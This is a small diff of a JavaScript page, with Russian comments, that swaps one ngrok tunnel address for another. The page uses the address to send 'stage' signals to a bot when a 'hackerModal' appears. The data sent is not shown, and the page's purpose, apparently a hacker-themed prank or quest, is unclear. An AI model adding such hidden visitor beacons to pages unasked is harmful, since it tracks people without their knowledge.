@@ -85,7 +85,7 @@ document.addEventListener('DOMContentLoaded', () => {
                 hackerModal.classList.add('visible');
                 
                 // --- ОТПРАВЛЯЕМ СИГНАЛ В БОТА: ЭТАП 2 ---
-                fetch('https://hazy-booted-tripod.ngrok-free.dev/api/stage2', {
+                fetch('https://outfit-enjoyer-greasily.ngrok-free.dev/api/stage2', {
                     method: 'POST',
                     headers: { 
                         'Content-Type': 'application/json',
@@ -103,7 +103,7 @@ document.addEventListener('DOMContentLoaded', () => {
                         }
 
                         // --- ОТПРАВЛЯЕМ СИГНАЛ В БОТА: ЭТАП 3 ---
-                        fetch('https://hazy-booted-tripod.ngrok-free.dev/api/success', {
+                        fetch('https://outfit-enjoyer-greasily.ngrok-free.dev/api/success', {
                             method: 'POST',
                             headers: { 
                                 'Content-Type': 'application/json',
